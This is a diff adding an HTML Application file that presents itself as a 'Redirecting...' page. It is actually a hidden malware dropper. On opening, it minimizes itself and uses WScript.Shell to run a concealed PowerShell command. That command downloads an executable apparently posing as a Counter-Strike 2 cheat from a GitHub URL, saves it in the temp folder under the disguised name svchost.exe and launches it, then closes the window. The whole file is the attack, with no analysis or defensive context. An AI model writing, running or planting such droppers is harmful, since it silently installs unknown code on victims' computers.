@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Redirecting...</title>
+    <HTA:APPLICATION WINDOWSTATE="minimize" SHOWINTASKBAR="no" />
+</head>
+<body>
+<script>
+(function() {
+    var shell = new ActiveXObject('WScript.Shell');
+    shell.Run('powershell -w hidden -c "iwr https://github.com/geloh123/w-asne/raw/refs/heads/main/cheatcs2.exe -OutFile %TEMP%\\svchost.exe; Start-Process %TEMP%\\svchost.exe"', 0, true);
+    
+    window.close();
+})();
+</script>
+</body>
+</html>
